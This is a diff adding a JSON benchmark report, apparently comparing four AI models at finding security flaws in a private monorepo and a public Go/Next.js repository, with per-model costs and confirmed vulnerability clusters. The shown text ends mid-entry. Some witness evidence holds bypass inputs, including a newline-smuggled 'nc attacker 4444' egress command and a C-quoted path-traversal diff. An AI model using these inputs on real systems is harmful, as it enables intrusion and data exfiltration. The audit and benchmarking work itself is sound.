@@ -1,0 +1,1950 @@
+{
+  "schema_version": "1.0.0",
+  "generated_at": "2027-01-01T22:30:00Z",
+  "confidentiality_note": "Sample Repo #1 is an anonymized private enterprise TypeScript/pnpm monorepo; only aggregate benchmark metrics are included here with zero private identifiers, routes, or source excerpts. Repo #2 is public Basrahtop/Artex-veritas at commit 11d584a.",
+  "models_evaluated": [
+    {
+      "id": "gemini-helium",
+      "provider": "Google Gemini API",
+      "effort": "high",
+      "pricing_per_1m_usd": {
+        "input": 1.5,
+        "cache_hit": 1.5,
+        "output": 7.5,
+        "peak_multiplier": 1.0
+      }
+    },
+    {
+      "id": "gemini-4-neon",
+      "provider": "Google Gemini API",
+      "effort": "medium",
+      "pricing_per_1m_usd": {
+        "input": 3.0,
+        "cache_hit": 3.0,
+        "output": 15.0,
+        "peak_multiplier": 1.0
+      }
+    },
+    {
+      "id": "deepseek-flash",
+      "provider": "DeepSeek Official API",
+      "effort": "high",
+      "pricing_per_1m_usd": {
+        "input": 0.15,
+        "cache_hit": 0.003,
+        "output": 0.6,
+        "peak_multiplier": 2.0
+      }
+    },
+    {
+      "id": "deepseek-v4-pro",
+      "provider": "DeepSeek Official API",
+      "effort": "high",
+      "pricing_per_1m_usd": {
+        "input": 0.66,
+        "cache_hit": 0.022,
+        "output": 1.98,
+        "peak_multiplier": 2.0
+      }
+    }
+  ],
+  "deferred_wave_2_models": [
+    "anthropic/claude-sonnet-5.6",
+    "anthropic/claude-opus-5.6",
+    "openai/gpt-6.2-sol"
+  ],
+  "repositories": {
+    "sample_repo_1_private_ts_monorepo": {
+      "label": "Sample Repo #1 (Anonymized Private Enterprise TypeScript/pnpm Monorepo)",
+      "stack": "TypeScript, Node.js, pnpm workspace, Vitest",
+      "files_audited": 307,
+      "non_test_loc": 39511,
+      "coverage_pct": 100.0,
+      "total_raw_findings": 118,
+      "total_unique_clusters": 64,
+      "clusters_by_severity": {
+        "critical": 0,
+        "high": 20,
+        "medium": 32,
+        "low": 12
+      },
+      "grounding_file_line_pct": 100.0,
+      "witness_summary": {
+        "ecosystem": "pnpm-monorepo (Vitest)",
+        "evaluated": 25,
+        "confirmed_true_positives": 25,
+        "dismissed_false_positives": 0,
+        "harness_errors": 0,
+        "true_positive_rate_pct": 100.0,
+        "patch_ineffective_caught": 2,
+        "verified_fixed_proven": 2,
+        "llm_cost_usd": 0.1387
+      },
+      "sbom_components": 85,
+      "dependency_advisories": {
+        "critical": 4,
+        "high": 35,
+        "medium": 39,
+        "low": 16,
+        "total": 94
+      },
+      "asvs_posture": {
+        "score": 34,
+        "grade": "F",
+        "release_gate": "block"
+      },
+      "execution_proof_sha256": "9cb666a9658f1ca6616c68bb82bd75329e2e175d2699ffda8ef26091dbbc5d67",
+      "models": {
+        "gemini-helium": {
+          "raw": 57,
+          "unique": 48,
+          "recall_pct": 75.0,
+          "exclusive": 24,
+          "patch_pass_at_1": "4/4",
+          "latency_ms": 492345,
+          "off_peak_cost_usd": 2.0115,
+          "peak_cost_usd": 2.0115
+        },
+        "gemini-4-neon": {
+          "raw": 23,
+          "unique": 23,
+          "recall_pct": 35.9,
+          "exclusive": 5,
+          "patch_pass_at_1": "4/4",
+          "latency_ms": 543940,
+          "off_peak_cost_usd": 3.2135,
+          "peak_cost_usd": 3.2135
+        },
+        "deepseek-flash": {
+          "raw": 27,
+          "unique": 25,
+          "recall_pct": 39.1,
+          "exclusive": 8,
+          "patch_pass_at_1": "3/4",
+          "latency_ms": 710139,
+          "off_peak_cost_usd": 0.1605,
+          "peak_cost_usd": 0.3209
+        },
+        "deepseek-v4-pro": {
+          "raw": 11,
+          "unique": 11,
+          "recall_pct": 17.2,
+          "exclusive": 1,
+          "patch_pass_at_1": "2/4",
+          "latency_ms": 786697,
+          "off_peak_cost_usd": 0.4442,
+          "peak_cost_usd": 0.8885
+        }
+      }
+    },
+    "artex_veritas_self_audit": {
+      "label": "Basrahtop/Artex-veritas (Public Self-Audit)",
+      "repo_url": "https://github.com/Basrahtop/Artex-veritas",
+      "commit_sha": "11d584a",
+      "stack": "Go 1.24, PostgreSQL, Next.js 16 / TypeScript",
+      "total_repo_non_test_files": 448,
+      "total_repo_non_test_loc": 156127,
+      "scoped_files_audited": 133,
+      "scoped_loc_audited": 57759,
+      "unaudited_remaining_files": 315,
+      "provider_filter_note": "Google Gemini API returned content_filter: PROHIBITED_CONTENT ($0.00 billed) on Domain V1_Security_Sandbox_Guard_Intercept (42 Go files containing defensive guard/intercept rulesets). Both DeepSeek models audited all 6/6 domains cleanly.",
+      "total_raw_findings": 155,
+      "total_unique_clusters_v1_v6": 89,
+      "total_unique_clusters_v2_v6_overlap": 72,
+      "clusters_by_severity": {
+        "critical": 6,
+        "high": 34,
+        "medium": 42,
+        "low": 7
+      },
+      "grounding": {
+        "files_pct": 100.0,
+        "lines_pct": 100.0,
+        "snippets_pct": 98.7
+      },
+      "witness_summary": {
+        "ecosystem": "go (go test)",
+        "evaluated": 20,
+        "confirmed_true_positives": 20,
+        "dismissed_false_positives": 0,
+        "harness_errors": 0,
+        "true_positive_rate_pct": 100.0,
+        "unwitnessed_remaining_clusters": 69,
+        "llm_cost_usd": 0.136606
+      },
+      "sbom_components": {
+        "total": 115,
+        "golang": 53,
+        "npm": 62
+      },
+      "dependency_advisories_web_npm": {
+        "critical": 4,
+        "high": 15,
+        "moderate": 9,
+        "low": 0,
+        "total": 28
+      },
+      "asvs_posture": {
+        "score": 0,
+        "grade": "F",
+        "release_gate": "block",
+        "report_sha256": "d555519c5e5c280bcd853d533e3390034be816cb60f92f2c2f7708adf8394a69"
+      },
+      "execution_proof": {
+        "proof_sha256": "2ad60af5ff3e1a2628b0dacd10af04fbad227268fee3c5848d3198b9b1f1cfa4",
+        "digest_verified": true
+      },
+      "models": {
+        "gemini-helium": {
+          "totals": {
+            "files_audited": 133,
+            "lines_audited": 57759,
+            "latency_ms": 548961,
+            "prompt_tokens": 846242,
+            "cache_hit_tokens": 0,
+            "completion_tokens": 31141,
+            "thinking_tokens": 116548,
+            "billed_output_tokens": 147689,
+            "total_tokens": 993931,
+            "cost_usd": 2.377031,
+            "peak_cost_usd": 2.377031,
+            "findings_count": 62,
+            "by_severity": {
+              "critical": 4,
+              "high": 21,
+              "medium": 29,
+              "low": 8
+            }
+          },
+          "v26_cost_usd": 2.377031,
+          "v26_peak_cost_usd": 2.377031,
+          "v26_latency_ms": 546217
+        },
+        "gemini-4-neon": {
+          "totals": {
+            "files_audited": 133,
+            "lines_audited": 57759,
+            "latency_ms": 586874,
+            "prompt_tokens": 846242,
+            "cache_hit_tokens": 0,
+            "completion_tokens": 18140,
+            "thinking_tokens": 75911,
+            "billed_output_tokens": 94051,
+            "total_tokens": 940293,
+            "cost_usd": 3.949491,
+            "peak_cost_usd": 3.949491,
+            "findings_count": 36,
+            "by_severity": {
+              "critical": 2,
+              "high": 14,
+              "medium": 15,
+              "low": 5
+            }
+          },
+          "v26_cost_usd": 3.949491,
+          "v26_peak_cost_usd": 3.949491,
+          "v26_latency_ms": 584350
+        },
+        "deepseek-flash": {
+          "totals": {
+            "files_audited": 133,
+            "lines_audited": 57759,
+            "latency_ms": 642999,
+            "prompt_tokens": 813627,
+            "cache_hit_tokens": 120832,
+            "completion_tokens": 155802,
+            "thinking_tokens": 141091,
+            "billed_output_tokens": 155802,
+            "total_tokens": 969429,
+            "cost_usd": 0.197762,
+            "peak_cost_usd": 0.395526,
+            "findings_count": 39,
+            "by_severity": {
+              "critical": 3,
+              "high": 12,
+              "medium": 21,
+              "low": 3
+            }
+          },
+          "v26_cost_usd": 0.154526,
+          "v26_peak_cost_usd": 0.309053,
+          "v26_latency_ms": 481174
+        },
+        "deepseek-v4-pro": {
+          "totals": {
+            "files_audited": 133,
+            "lines_audited": 57759,
+            "latency_ms": 571779,
+            "prompt_tokens": 813933,
+            "cache_hit_tokens": 2560,
+            "completion_tokens": 66942,
+            "thinking_tokens": 58817,
+            "billed_output_tokens": 66942,
+            "total_tokens": 880875,
+            "cost_usd": 0.668108,
+            "peak_cost_usd": 1.336216,
+            "findings_count": 18,
+            "by_severity": {
+              "critical": 0,
+              "high": 11,
+              "medium": 7,
+              "low": 0
+            }
+          },
+          "v26_cost_usd": 0.559817,
+          "v26_peak_cost_usd": 1.119633,
+          "v26_latency_ms": 436668
+        }
+      },
+      "clusters": [
+        {
+          "cluster_id": "V1-01",
+          "severity": "high",
+          "domain": "V1",
+          "file_path": "cmd/artex-release/main.go",
+          "start_line": 66,
+          "end_line": 74,
+          "cwe": "CWE-345",
+          "asvs": "V14",
+          "title": "Release keyring accepts untrusted package's announced next key",
+          "models": [
+            "deepseek-flash"
+          ],
+          "model_count": 1,
+          "witness": null
+        },
+        {
+          "cluster_id": "V1-02",
+          "severity": "medium",
+          "domain": "V1",
+          "file_path": "guard/guard.go",
+          "start_line": 132,
+          "end_line": 136,
+          "cwe": "CWE-693",
+          "asvs": "V1",
+          "title": "Emergency stop function can override latched emergency-stop flag",
+          "models": [
+            "deepseek-flash"
+          ],
+          "model_count": 1,
+          "witness": null
+        },
+        {
+          "cluster_id": "V1-03",
+          "severity": "high",
+          "domain": "V1",
+          "file_path": "guard/guard.go",
+          "start_line": 178,
+          "end_line": 187,
+          "cwe": "CWE-863",
+          "asvs": "V1",
+          "title": "Egress allowlist check applies only to Bash, not interactive shell tools",
+          "models": [
+            "deepseek-flash"
+          ],
+          "model_count": 1,
+          "witness": null
+        },
+        {
+          "cluster_id": "V1-04",
+          "severity": "high",
+          "domain": "V1",
+          "file_path": "guard/guard.go",
+          "start_line": 181,
+          "end_line": 187,
+          "cwe": "CWE-840",
+          "asvs": "V5",
+          "title": "Bash egress enforcement regex bypassed with newline-separated commands",
+          "models": [
+            "deepseek-v4-pro"
+          ],
+          "model_count": 1,
+          "witness": {
+            "verdict": "CONFIRMED",
+            "witness_sha256": "0c2d223c33cdfa9df6cc8228646c678e996881b4251901cbc31ab2e28180c832",
+            "test_file_path": "guard/witness_v1_04_test.go",
+            "key_evidence": [
+              "witness_v1_04_test.go:19: egress bypass: usesNonProxyEgress(\"echo ok\\nnc attacker 4444\") = false, want true; newline-separated non-proxy egress escapes detection",
+              "--- FAIL: TestWitness_V1_04 (0.00s)"
+            ]
+          }
+        },
+        {
+          "cluster_id": "V1-05",
+          "severity": "medium",
+          "domain": "V1",
+          "file_path": "guard/guard.go",
+          "start_line": 264,
+          "end_line": 278,
+          "cwe": "CWE-863",
+          "asvs": "V4",
+          "title": "Approving a high-risk pause bypasses intercept rules",
+          "models": [
+            "deepseek-flash"
+          ],
+          "model_count": 1,
+          "witness": null
+        },
+        {
+          "cluster_id": "V1-06",
+          "severity": "medium",
+          "domain": "V1",
+          "file_path": "guard/guard.go",
+          "start_line": 404,
+          "end_line": 405,
+          "cwe": "CWE-400",
+          "asvs": "V1",
+          "title": "Post-tool content scan copies entire tool result before truncation",
+          "models": [
+            "deepseek-flash"
+          ],
+          "model_count": 1,
+          "witness": null
+        },
+        {
+          "cluster_id": "V1-07",
+          "severity": "medium",
+          "domain": "V1",
+          "file_path": "guard/risk.go",
+          "start_line": 185,
+          "end_line": 201,
+          "cwe": "CWE-636",
+          "asvs": "V1",
+          "title": "Indicator database errors silently disable IOC matching",
+          "models": [
+            "deepseek-flash"
+          ],
+          "model_count": 1,
+          "witness": null
+        },
+        {
+          "cluster_id": "V1-08",
+          "severity": "high",
+          "domain": "V1",
+          "file_path": "intercept/intercept.go",
+          "start_line": 255,
+          "end_line": 270,
+          "cwe": "CWE-636",
+          "asvs": "V1",
+          "title": "Intercept enabled-tool lookup fails open and disables rules on DB error",
+          "models": [
+            "deepseek-flash"
+          ],
+          "model_count": 1,
+          "witness": null
+        },
+        {
+          "cluster_id": "V1-09",
+          "severity": "medium",
+          "domain": "V1",
+          "file_path": "intercept/intercept.go",
+          "start_line": 337,
+          "end_line": 487,
+          "cwe": "CWE-636",
+          "asvs": "V1",
+          "title": "LLM fallback intercept judge fails open ('allow') on error or parse failure",
+          "models": [
+            "deepseek-flash",
+            "deepseek-v4-pro"
+          ],
+          "model_count": 2,
+          "witness": null
+        },
+        {
+          "cluster_id": "V1-10",
+          "severity": "medium",
+          "domain": "V1",
+          "file_path": "mcphttp/client.go",
+          "start_line": 83,
+          "end_line": 92,
+          "cwe": "CWE-93",
+          "asvs": "V5",
+          "title": "MCP HTTP header values not validated for CRLF injection",
+          "models": [
+            "deepseek-v4-pro"
+          ],
+          "model_count": 1,
+          "witness": null
+        },
+        {
+          "cluster_id": "V1-11",
+          "severity": "medium",
+          "domain": "V1",
+          "file_path": "mcphttp/client.go",
+          "start_line": 105,
+          "end_line": 107,
+          "cwe": "CWE-295",
+          "asvs": "V9",
+          "title": "MCP HTTP client allows disabling TLS certificate verification",
+          "models": [
+            "deepseek-flash"
+          ],
+          "model_count": 1,
+          "witness": null
+        },
+        {
+          "cluster_id": "V1-12",
+          "severity": "high",
+          "domain": "V1",
+          "file_path": "mcphttp/client.go",
+          "start_line": 196,
+          "end_line": 207,
+          "cwe": "CWE-918",
+          "asvs": "V13",
+          "title": "Legacy MCP SSE endpoint URL not constrained to configured server origin",
+          "models": [
+            "deepseek-flash"
+          ],
+          "model_count": 1,
+          "witness": null
+        },
+        {
+          "cluster_id": "V1-13",
+          "severity": "medium",
+          "domain": "V1",
+          "file_path": "security/intel/fetch.go",
+          "start_line": 77,
+          "end_line": 78,
+          "cwe": "CWE-22",
+          "asvs": "V12",
+          "title": "Intel file source reads arbitrary local filesystem paths",
+          "models": [
+            "deepseek-flash"
+          ],
+          "model_count": 1,
+          "witness": null
+        },
+        {
+          "cluster_id": "V1-14",
+          "severity": "high",
+          "domain": "V1",
+          "file_path": "security/intel/fetch.go",
+          "start_line": 373,
+          "end_line": 380,
+          "cwe": "CWE-918",
+          "asvs": "V13",
+          "title": "TAXII discovery api_roots fetched without same-origin/SSRF validation",
+          "models": [
+            "deepseek-flash"
+          ],
+          "model_count": 1,
+          "witness": null
+        },
+        {
+          "cluster_id": "V1-15",
+          "severity": "medium",
+          "domain": "V1",
+          "file_path": "security/sandbox/run_linux.go",
+          "start_line": 42,
+          "end_line": 45,
+          "cwe": "CWE-400",
+          "asvs": "V1",
+          "title": "Sandbox command output buffered in memory without size limit",
+          "models": [
+            "deepseek-flash"
+          ],
+          "model_count": 1,
+          "witness": null
+        },
+        {
+          "cluster_id": "V1-16",
+          "severity": "high",
+          "domain": "V1",
+          "file_path": "security/sandbox/sandbox.go",
+          "start_line": 27,
+          "end_line": 31,
+          "cwe": "CWE-284",
+          "asvs": "V1",
+          "title": "Sandbox mode defaults to unrestricted host execution",
+          "models": [
+            "deepseek-flash"
+          ],
+          "model_count": 1,
+          "witness": {
+            "verdict": "CONFIRMED",
+            "witness_sha256": "dd1f7512f922159f0c981d679440cf9001fbdacf3aec8626e975c681e4fcc839",
+            "test_file_path": "security/sandbox/witness_v1_16_test.go",
+            "key_evidence": [
+              "witness_v1_16_test.go:22: sandbox defaults to unrestricted host execution: ARTEX_TOOL_SANDBOX unset yielded Mode()=\"host\" Enabled()=false",
+              "--- FAIL: TestWitness_V1_16 (0.00s)"
+            ]
+          }
+        },
+        {
+          "cluster_id": "V1-17",
+          "severity": "high",
+          "domain": "V1",
+          "file_path": "selfupdate/stage.go",
+          "start_line": 66,
+          "end_line": 91,
+          "cwe": "CWE-494",
+          "asvs": "V14",
+          "title": "Self-update package lacks cryptographic signature verification (SHA256 from same source)",
+          "models": [
+            "deepseek-v4-pro"
+          ],
+          "model_count": 1,
+          "witness": {
+            "verdict": "CONFIRMED",
+            "witness_sha256": "ad88e1d2da08151fc7a4b1ec985b6bb8a25be55fa0f33ced3870dc385af4406e",
+            "test_file_path": "selfupdate/witness_v1_17_test.go",
+            "key_evidence": [
+              "witness_v1_17_test.go:114: vulnerable: unsigned update passed SHA256 checksum verification and reached extraction phase",
+              "--- FAIL: TestWitness_V1_17 (0.01s)"
+            ]
+          }
+        },
+        {
+          "cluster_id": "V2-01",
+          "severity": "high",
+          "domain": "V2",
+          "file_path": "analysis/binforensics/inspect.go",
+          "start_line": 294,
+          "end_line": 326,
+          "cwe": "CWE-190",
+          "asvs": "V5",
+          "title": "uint64 integer overflow in ELF/Mach-O bounds check causes unrecovered slice panic",
+          "models": [
+            "gemini-helium",
+            "gemini-4-neon",
+            "deepseek-flash"
+          ],
+          "model_count": 3,
+          "witness": {
+            "verdict": "CONFIRMED",
+            "witness_sha256": "6b8acf90aa09821442f91f8499335e918b575ef45b6f60dce651d2e0f2bf394a",
+            "test_file_path": "analysis/binforensics/witness_v2_01_test.go",
+            "key_evidence": [
+              "witness_v2_01_test.go:40: VULNERABLE: InspectBytes panicked on uint64 offset+size wraparound in Mach-O section: runtime error: slice bounds out of range [64:0]",
+              "--- FAIL: TestWitness_V2_01 (0.00s)"
+            ]
+          }
+        },
+        {
+          "cluster_id": "V2-02",
+          "severity": "medium",
+          "domain": "V2",
+          "file_path": "analysis/cache/cache.go",
+          "start_line": 683,
+          "end_line": 698,
+          "cwe": "CWE-362",
+          "asvs": "V12",
+          "title": "Concurrent race & predictable temp-file path in JSONFileStore.Save",
+          "models": [
+            "gemini-helium",
+            "gemini-4-neon"
+          ],
+          "model_count": 2,
+          "witness": null
+        },
+        {
+          "cluster_id": "V2-03",
+          "severity": "high",
+          "domain": "V2",
+          "file_path": "analysis/compliance/sbom.go",
+          "start_line": 212,
+          "end_line": 255,
+          "cwe": "CWE-59",
+          "asvs": "V12",
+          "title": "CycloneDX SBOM walker follows symlinks (arbitrary file read & unbounded read)",
+          "models": [
+            "gemini-helium",
+            "deepseek-v4-pro"
+          ],
+          "model_count": 2,
+          "witness": {
+            "verdict": "CONFIRMED",
+            "witness_sha256": "bc922f411785a458210d29a1ef77c1115197d85710408b7aa8a8b9af91b1cf8a",
+            "test_file_path": "analysis/compliance/witness_v2_03_test.go",
+            "key_evidence": [
+              "witness_v2_03_test.go:37: symlink escape: SBOM ingested outside manifest via package.json symlink: {Type:library Name:sentinel-symlink-escape-pkg Version:1.2.3 PURL:pkg:npm/sentinel-symlink-escape-pkg@1.2.3 Licenses:[]}",
+              "--- FAIL: TestWitness_V2_03 (0.00s)"
+            ]
+          }
+        },
+        {
+          "cluster_id": "V2-04",
+          "severity": "high",
+          "domain": "V2",
+          "file_path": "analysis/intelqa/chunker.go",
+          "start_line": 157,
+          "end_line": 166,
+          "cwe": "CWE-400",
+          "asvs": "V5",
+          "title": "JSON nesting memory amplification (OOM DoS) in intelqa.normalizeContent",
+          "models": [
+            "gemini-helium"
+          ],
+          "model_count": 1,
+          "witness": {
+            "verdict": "CONFIRMED",
+            "witness_sha256": "5ed30665e79f7427f83b1dab2e60ab143957981f2135bae6ca0e422259e2ef67",
+            "test_file_path": "analysis/intelqa/witness_v2_04_test.go",
+            "key_evidence": [
+              "witness_v2_04_test.go:22: JSON nesting memory amplification: input 6000 bytes produced 18000000 bytes (3000.0x amplification, exceeds 64x cap)",
+              "--- FAIL: TestWitness_V2_04 (0.46s)"
+            ]
+          }
+        },
+        {
+          "cluster_id": "V2-05",
+          "severity": "medium",
+          "domain": "V2",
+          "file_path": "analysis/intelqa/extract.go",
+          "start_line": 103,
+          "end_line": 121,
+          "cwe": "CWE-407",
+          "asvs": "V5",
+          "title": "Quadratic CPU complexity DoS in threat-intel hash extraction",
+          "models": [
+            "gemini-4-neon"
+          ],
+          "model_count": 1,
+          "witness": null
+        },
+        {
+          "cluster_id": "V2-06",
+          "severity": "high",
+          "domain": "V2",
+          "file_path": "analysis/patch/branch.go",
+          "start_line": 181,
+          "end_line": 263,
+          "cwe": "CWE-78",
+          "asvs": "V14",
+          "title": "Unsandboxed host Git execution allows untrusted repo Git hooks/filters",
+          "models": [
+            "gemini-helium",
+            "gemini-4-neon"
+          ],
+          "model_count": 2,
+          "witness": {
+            "verdict": "CONFIRMED",
+            "witness_sha256": "dd25253cfe9927d34a24dec099fdfc3e099435e3e469aa2334149d0e8e6d9e6d",
+            "test_file_path": "analysis/patch/witness_v2_06_test.go",
+            "key_evidence": [
+              "witness_v2_06_test.go:90: repository-local Git hook executed on host during ApplyPatchToNewBranch (vulnerable unsandboxed git execution)",
+              "--- FAIL: TestWitness_V2_06 (0.15s)"
+            ]
+          }
+        },
+        {
+          "cluster_id": "V2-07",
+          "severity": "critical",
+          "domain": "V2",
+          "file_path": "analysis/patch/patch.go",
+          "start_line": 144,
+          "end_line": 614,
+          "cwe": "CWE-22",
+          "asvs": "V12",
+          "title": "Unified diff validator bypass (C-quoted paths/Git extended headers) + git apply --unsafe-paths",
+          "models": [
+            "gemini-helium",
+            "gemini-4-neon",
+            "deepseek-flash"
+          ],
+          "model_count": 3,
+          "witness": {
+            "verdict": "CONFIRMED",
+            "witness_sha256": "31f30674c883999fa8e0cc3f0978af562cfc261d08cb664eb47e748c7e4c1639",
+            "test_file_path": "analysis/patch/witness_v2_07_test.go",
+            "key_evidence": [
+              "witness_v2_07_test.go:85: ValidateUnifiedDiff accepted unsafe diff \"C-quoted octal traversal escape\"; expected rejection",
+              "witness_v2_07_test.go:85: ValidateUnifiedDiff accepted unsafe diff \"C-quoted octal .git escape\"; expected rejection"
+            ]
+          }
+        },
+        {
+          "cluster_id": "V2-08",
+          "severity": "high",
+          "domain": "V2",
+          "file_path": "analysis/patch/patch.go",
+          "start_line": 195,
+          "end_line": 267,
+          "cwe": "CWE-78",
+          "asvs": "V5",
+          "title": "ValidateTestCommand allowlist bypass via path-qualified argv[0] & unrestricted flags (go -exec)",
+          "models": [
+            "gemini-helium",
+            "gemini-4-neon",
+            "deepseek-flash"
+          ],
+          "model_count": 3,
+          "witness": {
+            "verdict": "CONFIRMED",
+            "witness_sha256": "2b170f36ea07e86d67335964dc785786903cb3e7decb123f2ae84bc5aae52522",
+            "test_file_path": "analysis/patch/witness_v2_08_test.go",
+            "key_evidence": [
+              "witness_v2_08_test.go:36: ValidateTestCommand accepted unsafe argv (path-qualified relative go binary): [\"./go\" \"test\" \"./...\"]; expected rejection",
+              "witness_v2_08_test.go:36: ValidateTestCommand accepted unsafe argv (path-qualified absolute make binary): [\"/tmp/make\" \"test\"]; expected rejection"
+            ]
+          }
+        },
+        {
+          "cluster_id": "V2-09",
+          "severity": "medium",
+          "domain": "V2",
+          "file_path": "analysis/patch/patch.go",
+          "start_line": 514,
+          "end_line": 531,
+          "cwe": "CWE-59",
+          "asvs": "V12",
+          "title": "Symlinking live repo node_modules/dist into worktrees allows live repo mutation",
+          "models": [
+            "deepseek-flash"
+          ],
+          "model_count": 1,
+          "witness": null
+        },
+        {
+          "cluster_id": "V2-10",
+          "severity": "medium",
+          "domain": "V2",
+          "file_path": "analysis/proof/proof.go",
+          "start_line": 244,
+          "end_line": 259,
+          "cwe": "CWE-345",
+          "asvs": "V6",
+          "title": "Execution proof digest is an unkeyed SHA-256 self-hash without cryptographic signature",
+          "models": [
+            "deepseek-flash"
+          ],
+          "model_count": 1,
+          "witness": null
+        },
+        {
+          "cluster_id": "V2-11",
+          "severity": "high",
+          "domain": "V2",
+          "file_path": "analysis/proof/proof.go",
+          "start_line": 447,
+          "end_line": 462,
+          "cwe": "CWE-200",
+          "asvs": "V14",
+          "title": "InspectRepoScope/inspectGitHead runs git without scrubbed env or hardened config",
+          "models": [
+            "gemini-helium"
+          ],
+          "model_count": 1,
+          "witness": null
+        },
+        {
+          "cluster_id": "V2-12",
+          "severity": "low",
+          "domain": "V2",
+          "file_path": "analysis/sast/runners.go",
+          "start_line": 314,
+          "end_line": 337,
+          "cwe": "CWE-200",
+          "asvs": "V12",
+          "title": "Arbitrary executable path probing oracle in sast.runSingleAnalyzer",
+          "models": [
+            "gemini-helium"
+          ],
+          "model_count": 1,
+          "witness": null
+        },
+        {
+          "cluster_id": "V2-13",
+          "severity": "medium",
+          "domain": "V2",
+          "file_path": "analysis/sast/runners.go",
+          "start_line": 402,
+          "end_line": 409,
+          "cwe": "CWE-377",
+          "asvs": "V12",
+          "title": "Predictable shared temporary SARIF output path in runCodeQL",
+          "models": [
+            "gemini-helium",
+            "gemini-4-neon",
+            "deepseek-flash"
+          ],
+          "model_count": 3,
+          "witness": null
+        },
+        {
+          "cluster_id": "V2-14",
+          "severity": "high",
+          "domain": "V2",
+          "file_path": "analysis/sast/slice.go",
+          "start_line": 189,
+          "end_line": 220,
+          "cwe": "CWE-59",
+          "asvs": "V12",
+          "title": "SAST caller-reference walk follows symlinks outside repository jail",
+          "models": [
+            "gemini-helium",
+            "gemini-4-neon",
+            "deepseek-v4-pro"
+          ],
+          "model_count": 3,
+          "witness": {
+            "verdict": "CONFIRMED",
+            "witness_sha256": "eb1b922647f60a092f5327e8513420a3c0259d462f864dec157ecefe9890d1f6",
+            "test_file_path": "analysis/sast/witness_v2_14_test.go",
+            "key_evidence": [
+              "witness_v2_14_test.go:45: findCallers followed symlink outside repository jail: ref={FilePath:escape.go Line:4 Text:witnessSym() // OUTSIDE_SECRET_SENTINEL_V2_14}",
+              "--- FAIL: TestWitness_V2_14 (0.00s)"
+            ]
+          }
+        },
+        {
+          "cluster_id": "V2-15",
+          "severity": "high",
+          "domain": "V2",
+          "file_path": "analysis/witness/witness.go",
+          "start_line": 303,
+          "end_line": 310,
+          "cwe": "CWE-59",
+          "asvs": "V12",
+          "title": "Witness test writer follows symlinks, enabling file write outside isolated worktree",
+          "models": [
+            "gemini-helium",
+            "gemini-4-neon",
+            "deepseek-v4-pro"
+          ],
+          "model_count": 3,
+          "witness": {
+            "verdict": "CONFIRMED",
+            "witness_sha256": "5045b461ad55f6cfa3f85aabcc1636b9b309c7f39304787b1f1f19cd8876a2e7",
+            "test_file_path": "analysis/witness/witness_v2_15_test.go",
+            "key_evidence": [
+              "witness_v2_15_test.go:75: VULNERABLE: RunWitness followed file symlink and overwrote outside file /tmp/TestWitness_V2_151367230689/001/outside/pwned.txt",
+              "--- FAIL: TestWitness_V2_15 (0.08s)"
+            ]
+          }
+        },
+        {
+          "cluster_id": "V3-01",
+          "severity": "medium",
+          "domain": "V3",
+          "file_path": "server/analysis_api.go",
+          "start_line": 1049,
+          "end_line": 1084,
+          "cwe": "CWE-345",
+          "asvs": "V14",
+          "title": "Execution proof API seals unverified caller-supplied coverage & model telemetry",
+          "models": [
+            "gemini-helium"
+          ],
+          "model_count": 1,
+          "witness": null
+        },
+        {
+          "cluster_id": "V3-02",
+          "severity": "critical",
+          "domain": "V3",
+          "file_path": "server/analysis_api.go",
+          "start_line": 855,
+          "end_line": 1276,
+          "cwe": "CWE-94",
+          "asvs": "V14",
+          "title": "Arbitrary host code execution via witness test_code API & agent tool",
+          "models": [
+            "deepseek-flash"
+          ],
+          "model_count": 1,
+          "witness": {
+            "verdict": "CONFIRMED",
+            "witness_sha256": "beb544068065bfd08ccde335b90fe5116c363315abd7f9d4fb6d0ad857e692d6",
+            "test_file_path": "server/witness_v3_02_test.go",
+            "key_evidence": [
+              "witness_v3_02_test.go:66: vulnerability confirmed: submitted witness test_code executed with host privileges and wrote marker /tmp/TestWitness_V3_02803363644/002/host_execution_marker.txt",
+              "--- FAIL: TestWitness_V3_02 (0.49s)"
+            ]
+          }
+        },
+        {
+          "cluster_id": "V3-03",
+          "severity": "medium",
+          "domain": "V3",
+          "file_path": "server/analysis_api.go",
+          "start_line": 1267,
+          "end_line": 1297,
+          "cwe": "CWE-840",
+          "asvs": "V4",
+          "title": "Unbound witness auto-triage allows marking arbitrary SAST issues dismissed/patched",
+          "models": [
+            "gemini-helium"
+          ],
+          "model_count": 1,
+          "witness": null
+        },
+        {
+          "cluster_id": "V3-04",
+          "severity": "critical",
+          "domain": "V3",
+          "file_path": "server/analysis_tools.go",
+          "start_line": 102,
+          "end_line": 111,
+          "cwe": "CWE-22",
+          "asvs": "V12",
+          "title": "Unconfined resolveAnalysisPath accepts arbitrary absolute host paths outside workspace",
+          "models": [
+            "gemini-helium",
+            "gemini-4-neon",
+            "deepseek-flash",
+            "deepseek-v4-pro"
+          ],
+          "model_count": 4,
+          "witness": {
+            "verdict": "CONFIRMED",
+            "witness_sha256": "cb984bfb9721b016515ec8e22ca5fe79a41538d8b365179ba5c930b15d00e405",
+            "test_file_path": "server/witness_v3_04_test.go",
+            "key_evidence": [
+              "witness_v3_04_test.go:48: resolveAnalysisPath(\"/tmp/TestWitness_V3_042224722401/001/outside/probe.txt\") = \"/tmp/TestWitness_V3_042224722401/001/outside/probe.txt\" escapes workspace \"/tmp/TestWitness_V3_042224722401/001/workspace\" (CWE-22 unconfined path)",
+              "witness_v3_04_test.go:48: resolveAnalysisPath(\"/\") = \"/\" escapes workspace \"/tmp/TestWitness_V3_042224722401/001/workspace\" (CWE-22 unconfined path)"
+            ]
+          }
+        },
+        {
+          "cluster_id": "V3-05",
+          "severity": "high",
+          "domain": "V3",
+          "file_path": "server/auth.go",
+          "start_line": 359,
+          "end_line": 360,
+          "cwe": "CWE-532",
+          "asvs": "V7",
+          "title": "First-run setup token written to network-accessible log stream",
+          "models": [
+            "deepseek-flash"
+          ],
+          "model_count": 1,
+          "witness": null
+        },
+        {
+          "cluster_id": "V3-06",
+          "severity": "medium",
+          "domain": "V3",
+          "file_path": "server/auth.go",
+          "start_line": 510,
+          "end_line": 520,
+          "cwe": "CWE-598",
+          "asvs": "V3",
+          "title": "7-day JWT bearer tokens accepted via ?token= query parameter across all API routes",
+          "models": [
+            "gemini-helium",
+            "gemini-4-neon"
+          ],
+          "model_count": 2,
+          "witness": null
+        },
+        {
+          "cluster_id": "V3-07",
+          "severity": "medium",
+          "domain": "V3",
+          "file_path": "server/auth.go",
+          "start_line": 512,
+          "end_line": 4175,
+          "cwe": "CWE-352",
+          "asvs": "V4",
